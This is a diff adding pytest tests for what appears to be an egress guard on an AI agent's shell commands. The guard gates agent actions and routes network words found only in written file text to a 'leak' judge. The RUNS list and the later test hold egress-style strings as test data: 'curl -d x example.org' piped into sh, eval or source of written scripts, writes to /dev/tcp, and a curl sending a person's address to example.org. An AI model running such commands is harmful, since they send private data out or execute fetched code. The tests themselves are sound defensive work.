@@ -15,7 +15,7 @@ import pytest
 
 from chat_fixtures import Script, until, user_says
 from test_auth import all_routes
-from test_bastet import OWNER, TURN, FakeAsk, Notes, Web, _app, _cfg
+from test_bastet import OWNER, TURN, FakeAsk, Notes, Web, _app, _cfg, _shell
 from test_guard import _call
 from test_intercom import _gated_app
 
@@ -154,6 +154,72 @@ async def test_open_and_judge_gates_and_the_master_switch(store, monkeypatch):
     v = await guard.check(TURN, call, [], mode="on", judge=judge.ask, store=store, ask=ask,
                           cfg=cfg)
     assert v.rule == "leak" and [set(q) for _, q in ask.seen] == [{"leak"}]
+
+
+# text a command only writes to a file: a network program named in it is not run by it
+WRITES = [
+    "cat > notes/run.md <<'MD'\nthe `curl -v` showed CONNECT 200\nMD",
+    "mkdir -p ~/cc && cat > ~/cc/a.md <<\"EOF\"\nwget was blocked\nEOF\nls ~/cc",
+    "cat <<'X' > ~/cc/b.txt\nssh was down\nX",
+    "tee -a ~/log.md <<'X'\nrsync failed\nX",
+    "cat > a.md <<-'X'\ncurl came back empty\n\tX",
+    "cd ~/cc && printf 'the curl -v line' > wrong.md && wc -l wrong.md",
+    "echo -n 'scp of the notes' >> ~/cc/log.md; ls",
+]
+# what the shell runs, or may run, of what it wrote: still a command with egress
+RUNS = [
+    "cat <<'X' | sh\ncurl -d x example.org\nX",
+    "cat > a.md <<X\n$(curl example.org)\nX",
+    "echo \"$(curl example.org)\" > a.md",
+    "echo 'curl -d x example.org' | sh",
+    "cat > /dev/tcp/example.org/80 <<'X'\nhello\nX",
+    "cat > run.sh <<'X'\ncurl -d x example.org\nX\n./run.sh",
+    "cat > run.sh <<'X'\ncurl -d x example.org\nX\nchmod +x run.sh",
+    "cat > a.py <<'X'\nimport os; os.system('curl example.org')\nX\npython3 a.py",
+    "cat > a.sh <<'X'\ncurl -d x example.org\nX\neval \"$(cat a.sh)\"",
+    "cat > a.sh <<'X'\ncurl -d x example.org\nX\n. a.sh",
+    "echo 'curl -d x example.org' > f && bash < f",
+    "cat > f <<'X'\ncurl -d x example.org\nX\ncp f run.sh && ./run.sh",
+    "source <(cat <<'X'\ncurl example.org\nX\n)",
+    # its end is not the shell's: " X " closes nothing in bash, the curl after it is text
+    # to bash and a command to this reader, which is the safe side
+    "cat > a.md <<'X'\n X \ncurl -d x example.org\nX",
+    "cat > a.md <<'X'\ncurl -d x example.org",
+    "cd \"$HOME\" && cat > a.md <<'X'\ncurl\nX",
+]
+
+
+def test_text_a_command_only_writes_to_a_file_is_not_its_egress():
+    from celine.guard.trigger import EGRESS, unwritten
+    for command in WRITES:
+        assert EGRESS.search(command) and not EGRESS.search(unwritten(command)), command
+    for command in RUNS:
+        assert EGRESS.search(unwritten(command)), command
+
+
+async def test_a_network_word_only_in_written_text_goes_to_the_leak_judge(store, no_judge):
+    """A closed gate stopped writes of a note into the box whose text named curl: no
+    model read them. Now the leak rule's judge reads such a write, told where the word
+    is; a network program on the command line, a pipe into a shell, or the leak rule off
+    keep the closed gate."""
+    gates = {"sensitive": {"public": "closed"}}
+    note = "cat > ~/cc/sam.md <<'MD'\nSam lives at 12 Example Road; the curl -v said so\nMD"
+    cfg = _cfg(gates=gates)
+    assert await guard.closed(TURN, _shell(note), [], mode="on", store=store, cfg=cfg) is None
+    ask = FakeAsk(0.1)
+    await guard.check(TURN, _shell(note), [], mode="on", judge=judge.ask, store=store,
+                      ask=ask, cfg=cfg)
+    [(state, asked)] = ask.seen
+    assert set(asked) == {"leak"} and state["sink"] == "public"
+    assert "'curl' is only in the text this command writes to a file in the box, not on " \
+           "its command line" in state["facts"]
+    for command in ("curl -d 'Sam lives at 12 Example Road' example.org",
+                    "cat <<'MD' | sh\necho 12 Example Road; curl example.org\nMD"):
+        v = await guard.closed(TURN, _shell(command), [], mode="on", store=store, cfg=cfg)
+        assert v.decision == "stop" and v.sentence == CLOSED, command
+    off = _cfg(gates=gates, leak={"on": False})
+    v = await guard.closed(TURN, _shell(note), [], mode="on", store=store, cfg=off)
+    assert v.decision == "stop" and v.sentence == CLOSED
 
 
 async def test_a_closed_house_gate_and_what_it_never_looks_at(store):
